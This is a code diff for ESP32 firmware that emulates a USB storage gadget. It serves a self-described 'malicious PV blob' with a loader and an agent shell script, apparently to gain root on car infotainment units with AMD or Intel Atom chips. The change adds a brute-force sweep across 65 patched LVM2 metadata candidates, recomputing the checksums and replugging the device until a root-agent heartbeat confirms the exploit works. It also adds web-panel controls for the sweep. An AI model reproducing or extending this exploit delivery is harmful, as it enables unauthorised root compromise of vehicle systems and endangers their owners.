@@ -44,8 +44,15 @@
  *     F13 multi-chip: same sketch also builds for ESP32-P4 (p4_net.h): ESP32-P4-ETH-M wired
  *        Ethernet (IP101 PHY probe on GPIO31/52/51, DHCP, 192.168.77.1/30 fallback) or
  *        ESP32-P4 + ESP32-C6 / ESP32-C5 ESP-Hosted Wi-Fi (same AP+STA logic as S3; C5 20MHz
- *        SDIO + patched transport obj); "/" reports board ("S3" / "P4-ETH" / "P4-WIFI").
- *
+ *        SDIO + patched transport obj); "/" reports board ("S3" / "P4-ETH" / "P4-WIFI");
+ *     F14 Atom pe49 candidate rotation: the Atom blob's pe49 comes from 65 D-shifted candidates
+ *        (0x69C77 + D, D=-0x200..+0x200 step 0x10; #58 = 0x69E17 is the built-in default).
+ *        On every F6 re-enumeration the next candidate is patched into a RAM copy of the Atom
+ *        blob (6 decimal digits at offset 10044 + both LVM2 CRCs recomputed); a candidate is
+ *        locked as soon as the agent heartbeat arrives. chip=auto tries AMD once, then sweeps
+ *        all Atom candidates (~16s each, max 65 replugs); chip=atom sweeps from #58.
+ *        "/" adds atom_cand / atom_d / atom_fixed / auto_locked; POST /config?atom_cand=0..64
+ *        picks one manually (locked).
  * Virtual disk layout (128 MiB = 262144 x 512 B):
  *   LBA 0..20        malicious PV blob (loader in sector 0, metadata B_66030 AMD / Atom)
  *   LBA 131072..     agent shell script (16 sectors, served to the loader)
@@ -120,7 +127,7 @@ static const char *MDNS_NAME = "lvm-gadget";   // http://lvm-gadget.local/
 #define DEFAULT_CHIP         "auto"   // "auto" (AMD then Atom on replug) | "amd" | "atom"
 #define DEFAULT_APPS         "sys.hud,tesla.toolbox,carplay.native,root.cockpit,tailscale.vpn,zerotier.one"   // optional: set "" to disable auto-install of official apps
 #define DEFAULT_TOKEN        ""   // optional: control token (empty = random token generated on first boot)
-#define FW_TAG            "v2f12"
+#define FW_TAG            "v2f13"
 
 USBMSC MSC;
 WebServer server(80);
@@ -141,6 +148,76 @@ static uint32_t g_last_replug_try = 0;
 static volatile bool g_blob_atom = false; // F11: false = AMD blob (usb_blob_cmd), true = Atom blob
 static volatile bool g_replug_req = false; // F11: deferred mediaPresent re-enumeration request
 static_assert(sizeof(usb_blob_atom) == USB_BLOB_CMD_LEN, "Atom blob must have the same size as the AMD blob");
+
+// ---- F14: Atom pe49 candidate rotation (runtime patch of the Atom blob + LVM2 CRC recompute) ----
+// Atom blob layout (verified against usb_blob_atom.h):
+//   LBA8 (offset 4096) mda_header: checksum@4096, raw_locn[0] = {offset@4136, size@4144, crc@4152}
+//   raw_locn[0].offset = 0x600 -> VG text at 5632, size 5088; pe49 decimal digits at 10044 (6 chars "433687")
+#define ATOM_CAND_COUNT   65
+#define ATOM_CAND_DEFAULT 58            // 0x69E17 = 0x69C77 + 0x1A0 (built-in usb_blob_atom pe49)
+#define ATOM_PE49_BASE    432759u       // 0x69A77 = 0x69C77 - 0x200 (D = -512, candidate #0)
+#define ATOM_PE49_STEP    16u           // D step 0x10
+#define ATOM_PE49_OFF     10044
+#define ATOM_MDA_OFF      4096
+#define ATOM_MDA_LEN      512
+#define ATOM_RAWLOCN_CRC_OFF 4152       // ATOM_MDA_OFF + 56
+#define ATOM_TEXT_OFF     5632
+#define ATOM_TEXT_LEN     5088
+
+static uint8_t g_blob_buf[USB_BLOB_CMD_LEN];   // RAM copy for a rotated Atom candidate
+static const uint8_t *g_atom_blob = usb_blob_atom;
+static int  g_atom_cand = ATOM_CAND_DEFAULT;
+static bool g_atom_rot_ok = false;
+static volatile bool g_atom_fixed = false;     // agent heartbeat arrived on this candidate -> keep it
+static volatile bool g_auto_locked = false;    // chip=auto: winner found -> stop sweeping
+
+static uint32_t lvm_crc32(const uint8_t *p, size_t n) {
+  // LVM2 calc_crc: reflected CRC-32 (poly 0xEDB88320), init 0xF597A6CF, no final xor
+  // (same value as zlib.crc32(data, 0xF597A6CF ^ 0xFFFFFFFF) ^ 0xFFFFFFFF)
+  uint32_t crc = 0xF597A6CFu;
+  for (size_t i = 0; i < n; i++) {
+    crc ^= p[i];
+    for (int b = 0; b < 8; b++) crc = (crc & 1u) ? (0xEDB88320u ^ (crc >> 1)) : (crc >> 1);
+  }
+  return crc;
+}
+
+static void put_le32(uint8_t *p, uint32_t v) {
+  p[0] = (uint8_t)(v & 0xff);
+  p[1] = (uint8_t)((v >> 8) & 0xff);
+  p[2] = (uint8_t)((v >> 16) & 0xff);
+  p[3] = (uint8_t)((v >> 24) & 0xff);
+}
+
+static int atom_cand_d(int k) { return -512 + 16 * k; }
+
+static void atom_cand_init() {
+  g_atom_rot_ok = (USB_BLOB_CMD_LEN == 10752) && (memcmp(usb_blob_atom + ATOM_PE49_OFF, "433687", 6) == 0);
+  g_atom_cand = ATOM_CAND_DEFAULT;
+  g_atom_blob = usb_blob_atom;
+  g_atom_fixed = false;
+  g_auto_locked = false;
+}
+
+static void atom_cand_set(int k) {
+  if (!g_atom_rot_ok) { g_atom_blob = usb_blob_atom; return; }
+  if (k < 0) k = 0;
+  if (k >= ATOM_CAND_COUNT) k = ATOM_CAND_COUNT - 1;
+  g_atom_cand = k;
+  if (k == ATOM_CAND_DEFAULT) { g_atom_blob = usb_blob_atom; return; }
+  memcpy(g_blob_buf, usb_blob_atom, USB_BLOB_CMD_LEN);
+  char d[8];
+  snprintf(d, sizeof(d), "%06lu", (unsigned long)(ATOM_PE49_BASE + ATOM_PE49_STEP * (uint32_t)k));
+  memcpy(g_blob_buf + ATOM_PE49_OFF, d, 6);
+  put_le32(g_blob_buf + ATOM_RAWLOCN_CRC_OFF, lvm_crc32(g_blob_buf + ATOM_TEXT_OFF, ATOM_TEXT_LEN));
+  put_le32(g_blob_buf + ATOM_MDA_OFF, lvm_crc32(g_blob_buf + ATOM_MDA_OFF + 4, ATOM_MDA_LEN - 4));
+  g_atom_blob = g_blob_buf;
+}
+
+static void atom_cand_next() {
+  if (!g_atom_rot_ok) return;
+  atom_cand_set((g_atom_cand + 1) % ATOM_CAND_COUNT);
+}
 
 // ---- F13: network backend wrappers (S3 Wi-Fi / P4-ETH-M wired / P4 hosted Wi-Fi) ----
 static bool net_is_eth() {
@@ -434,7 +511,7 @@ static int32_t msc_read(uint32_t lba, uint32_t offset, void *buffer, uint32_t bu
   if (pos < USB_BLOB_CMD_LEN) {
     uint64_t n = USB_BLOB_CMD_LEN - pos;
     if (n > bufsize) n = bufsize;
-    const uint8_t *blob = g_blob_atom ? usb_blob_atom : usb_blob_cmd;   // F11: AMD / Atom variant
+    const uint8_t *blob = g_blob_atom ? g_atom_blob : usb_blob_cmd;   // F11/F14: AMD / (rotated) Atom blob
     memcpy(out, blob + (size_t)pos, (size_t)n);
   }
 
@@ -763,6 +840,14 @@ static void handleRoot() {
   outj += g_chip;
   outj += "\",\"blob\":\"";
   outj += g_blob_atom ? "atom" : "amd";
+  outj += "\",\"atom_cand\":";
+  outj += String(g_atom_cand);
+  outj += ",\"atom_d\":";
+  outj += String(atom_cand_d(g_atom_cand));
+  outj += ",\"atom_fixed\":";
+  outj += g_atom_fixed ? "true" : "false";
+  outj += ",\"auto_locked\":";
+  outj += g_auto_locked ? "true" : "false";
   outj += "\",\"apps_set\":";
   outj += g_apps.length() ? "true" : "false";
   outj += ",\"apps\":\"";
@@ -981,7 +1066,26 @@ static void handleConfig() {
     g_chip = c;
     g_prefs.putString("chip", c);
     g_blob_atom = (c == "atom");
+    atom_cand_init();      // F14: restart the Atom candidate sweep (#58) and clear the locks
     g_replug_req = true;   // re-enumerate so the car re-reads the (new) blob
+  }
+
+  if (server.hasArg("atom_cand")) {
+    String v = server.arg("atom_cand");
+    v.trim();
+    bool numok = v.length() > 0;
+    for (size_t i = 0; i < v.length(); i++) if (!isDigit(v[i])) numok = false;
+    int k = numok ? v.toInt() : -1;
+    if (!numok || k < 0 || k >= ATOM_CAND_COUNT) {
+      server.send(400, "application/json", "{\"ok\":false,\"error\":\"atom_cand must be 0..64\"}\n");
+      return;
+    }
+    g_chip = "atom";
+    g_prefs.putString("chip", "atom");
+    g_blob_atom = true;
+    atom_cand_set(k);
+    g_atom_fixed = true;   // manual pick: do not rotate away from it
+    g_replug_req = true;
   }
 
   if (server.hasArg("apps")) {
@@ -1175,7 +1279,7 @@ pre{white-space:pre-wrap;word-break:break-all;background:#0b0d11;padding:9px;min
 </div>
 <div class="card">
  <div class="row"><b>车机平台（LVM 载荷）</b> <span id="chipCur" class="dim"></span></div>
- <div class="row dim">AMD = Ryzen INFOZ；Atom = Intel MCU2（ice）。「自动」先试 AMD，若 45 秒内没等到 root agent，重插重试时自动换 Atom。</div>
+ <div class="row dim">AMD = Ryzen INFOZ；Atom = Intel MCU2（ice）。「自动」先试 AMD；45 秒没等到 root agent 就重枚举换 Atom，并每 ~16 秒轮换一个 pe49 候选（共 65 个 D 平移，#58 起步），命中即固定；也可 /config?atom_cand=0..64 手动指定。</div>
  <button onclick="setChip('auto')">自动（推荐）</button>
  <button onclick="setChip('amd')">AMD</button>
  <button onclick="setChip('atom')">Atom</button>
@@ -1266,7 +1370,17 @@ async function refresh(){
       ' cmd_id=' + j.cmd_id + ' out_len=' + j.out_len + ' uptime=' + j.uptime + 's fw=' + (j.fw || '?') +
       ' fixip=' + (j.fixip_set ? 1 : 0) + ' plaidbox=' + (j.plaidbox_set ? 1 : 0) +
       ' chip=' + (j.chip || '?') + ' blob=' + (j.blob || '?');
-    document.getElementById('chipCur').textContent = (j.chip && j.blob) ? ('当前 ' + j.chip + ' → blob ' + j.blob) : '';
+    if (j.chip && j.blob) {
+      let cs = '当前 ' + j.chip + ' → blob ' + j.blob;
+      if (j.blob === 'atom' && typeof j.atom_cand === 'number') {
+        const dd = j.atom_d | 0;
+        cs += ' · 候选 #' + j.atom_cand + ' (D=' + (dd >= 0 ? '+' : '-') + '0x' + Math.abs(dd).toString(16).toUpperCase() + ')' + (j.atom_fixed ? ' 已固定' : '');
+      }
+      if (j.chip === 'auto' && j.auto_locked) cs += ' · 已锁定';
+      document.getElementById('chipCur').textContent = cs;
+    } else {
+      document.getElementById('chipCur').textContent = '';
+    }
     document.getElementById('appsCur').textContent = j.apps_set ? ('已启用：' + j.apps) : '已关闭';
     renderFlow(j);
   } catch (e) {
@@ -1463,19 +1577,38 @@ static void agent_retrigger_supervise() {
     return;
   }
   uint32_t age_ms = 0;
-  if (agent_alive_now(&age_ms)) return;
+  if (agent_alive_now(&age_ms)) {
+    // F14: heartbeat arrived -> the blob currently served is the working one: lock it.
+    if (g_blob_atom && !g_atom_fixed) g_atom_fixed = true;
+    if (g_chip == "auto" && !g_auto_locked) g_auto_locked = true;
+    return;
+  }
   bool scanned;
   portENTER_CRITICAL(&g_mux);
   scanned = g_read_mda;
   portEXIT_CRITICAL(&g_mux);
   uint32_t now = millis();
   if (now < (scanned ? 45000u : 60000u)) return;   // grace period after boot
-  if (g_replug_count >= 6u) return;
+  // F14: attempt budget — chip=atom sweeps the remaining 64 candidates (#58 is the initial try);
+  // chip=auto tries AMD once, then sweeps all 65 Atom candidates.
+  uint32_t max_rep = 6u;
+  if (g_chip == "atom") max_rep = g_atom_rot_ok ? (ATOM_CAND_COUNT - 1u) : 6u;
+  else if (g_chip == "auto") max_rep = (g_auto_locked || !g_atom_rot_ok) ? 6u : ATOM_CAND_COUNT;
+  if (g_replug_count >= max_rep) return;
   uint32_t backoff = 15000u + g_replug_count * 15000u;
+  if (max_rep > 6u && backoff > 15000u) backoff = 15000u;   // keep a full sweep to ~16s/candidate
   if (g_last_replug_try != 0 && (uint32_t)(now - g_last_replug_try) < backoff) return;
   g_last_replug_try = now;
   g_replug_count++;
-  if (g_chip == "auto") g_blob_atom = !g_blob_atom;   // F11: AMD -> Atom -> AMD ... on each replug
+  // F11/F14: which blob to serve on this attempt
+  if (g_chip == "auto") {
+    if (!g_auto_locked) {
+      if (!g_blob_atom) { g_blob_atom = true; atom_cand_set(ATOM_CAND_DEFAULT); }   // AMD failed -> Atom #58
+      else if (!g_atom_fixed) atom_cand_next();                                     // next D candidate
+    }
+  } else if (g_chip == "atom") {
+    if (!g_atom_fixed) atom_cand_next();
+  }
   MSC.mediaPresent(false);
   delay(1200);
   MSC.mediaPresent(true);
@@ -1490,6 +1623,7 @@ void setup() {
   memset(g_stat, 0, sizeof(g_stat));
 
   load_config();
+  atom_cand_init();
   rebuild_agent_script();
 
   MSC.vendorID("ESP32");
